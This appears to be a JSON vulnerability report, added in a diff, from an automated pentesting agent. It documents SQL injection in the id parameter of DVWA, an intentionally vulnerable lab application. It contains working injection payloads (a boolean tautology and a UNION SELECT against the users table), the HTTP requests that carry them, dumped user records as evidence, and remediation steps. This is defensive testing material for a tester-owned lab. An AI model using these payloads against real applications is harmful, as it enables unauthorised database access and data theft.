@@ -1,0 +1,44 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page (id parameter)",
+    "severity": "medium",
+    "timestamp": "2026-12-11 15:27:23 UTC",
+    "description": "The `id` parameter of DVWA's SQL Injection page is concatenated directly into a SQL query without parameterization or escaping at Low security, allowing an authenticated attacker to alter query logic and read every user record from the backing users table.",
+    "impact": "Confirmed read of all user records (usernames and surnames for every account, e.g. admin, Gordon Brown, Hack Me) beyond the single record the page intends to show. In this single-user tester-owned lab, real-world business impact is nil; the weakness class is a full SQL injection capable of dumping the entire backing table (and with UNION/error techniques, arbitrary database content).",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "DVWA's Low-security SQLi handler (`/var/www/html/vulnerabilities/sqli/source/low.php`) builds its query by concatenating the raw `$_GET['id']` value into `SELECT first_name, last_name FROM ... WHERE user_id = '$id'` with no escaping, validation, or prepared statement. The boolean payload `' OR '1'='1` closes the string literal and makes the WHERE clause a tautology, so the loop renders every row of the users table. A follow-up UNION SELECT payload reached MySQL directly and produced a raw `mysqli_sql_exception` naming the query source file and line, confirming full control over the executed SQL text. The backend table's active name differs from `users` (the UNION reference to `dvwa.users` returned \"Table 'dvwa.users' doesn't exist\"), but the page's own query resolves the active users table and the boolean injection dumped all of its records.",
+    "poc_description": "1. Log in to DVWA with admin/password to obtain a PHP session. 2. Ensure security level is Low (via security.php). 3. GET the SQL Injection page with the benign parameter id=1 to record the baseline single-record response. 4. GET the page with the boolean payload `id=' OR '1'='1` — the response returns every user record instead of one. 5. Submit a UNION SELECT payload (e.g. `id=' UNION SELECT user,password FROM users-- -`) and observe the raw mysqli_sql_exception confirming the injected SQL fragment executes against the database.",
+    "poc_script_code": "```http\nGET /vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1\nHost: host.docker.internal:4280\nCookie: PHPSESSID=<authenticated-session>; security=low\n```\n\nBoolean injection (returns ALL user records):\n\n```http\nGET /vulnerabilities/sqli/?id=%27+OR+%271%27%3D%271&Submit=Submit HTTP/1.1\nHost: host.docker.internal:4280\nCookie: PHPSESSID=<authenticated-session>; security=low\n```\n\nUNION injection (proves arbitrary SQL fragment execution):\n\n```http\nGET /vulnerabilities/sqli/?id=%27+UNION+SELECT+user%2Cpassword+FROM+users--+-&Submit=Submit HTTP/1.1\nHost: host.docker.internal:4280\nCookie: PHPSESSID=<authenticated-session>; security=low\n```",
+    "remediation_steps": "Replace string-concatenated query construction in `vulnerabilities/sqli/source/low.php` with parameterized queries (mysqli prepared statements with bound parameters, or PDO). Never interpolate user input into SQL text. Additionally suppress raw driver exceptions from reaching responses and enforce least-privilege database credentials for the application user.",
+    "evidence": "Captured exchange: GET /vulnerabilities/sqli/?id=%27+OR+%271%27%3D%271&Submit=Submit (HTTP 200, 5246 bytes) returned all user records, including:\n\n```html\nID: ' OR '1'='1\nFirst name: admin\nSurname: admin\nID: ' OR '1'='1\nFirst name: Gordon\nSurname: Brown\nID: ' OR '1'='1\nFirst name: Hack\nSurname: Me\n```\n\nInjected UNION SELECT reaching the database unescaped (raw error leaked in response):\n\n```text\nFatal error: Uncaught mysqli_sql_exception: Table 'dvwa.users' doesn't exist in /var/www/html/vulnerabilities/sqli/source/low.php:11\nStack trace:\n#0 /var/www/html/vulnerabilities/sqli/source/low.php(11): mysqli_query(Object(mysqli), 'SELECT first_na...')\n```\n\nBaseline comparison: GET /vulnerabilities/sqli/?id=1&Submit=Submit returned only the single record `First name: admin / Surname: admin`, proving the boolean payload changed the result set.",
+    "assumptions": "Authenticated session (admin/password) is required to reach the page; the lab is intentionally vulnerable at Low security and owned by the tester. Real-world business impact is nil in this lab context.",
+    "counterevidence": "Actively checked for controls: (1) the benign baseline id=1 returns a single record while the injected payload returns every record — no input filtering altered the payload; (2) the injected UNION SELECT fragment reached MySQL and triggered a raw mysqli_sql_exception naming the query source, proving the input is concatenated into SQL unparameterized; (3) no WAF, escaping, or error suppression is present at Low security. The only mitigating constraint found is that the page sits behind an authenticated session, which reduces exposure but does not sanitize input. Note: the backing table's active name is not literally `users` — the UNION attempt against `users` failed with \"Table 'dvwa.users' doesn't exist\"; the boolean payload nonetheless returned the full user-record set from the active users table.",
+    "confidence": "high",
+    "confidence_rationale": "Working PoC executed against the live target with three captured proxy exchanges: benign baseline (ID 5), boolean injection returning all user records (ID 6), and UNION error-based proof of SQL fragment injection (ID 7). Payload works repeatably; no sanitization observed.",
+    "severity_change_conditions": "Demonstrating UNION-based extraction of arbitrary tables/columns (including password hashes) from the active database, or an unauthenticated reachable variant, would raise the impact rating.",
+    "fix_effort": "low",
+    "cvss": 4.3,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "L",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "5",
+      "6",
+      "7"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "1e6aa643",
+    "agent_name": "DVWA SQLi Exploitation & Reporting Agent"
+  }
+]
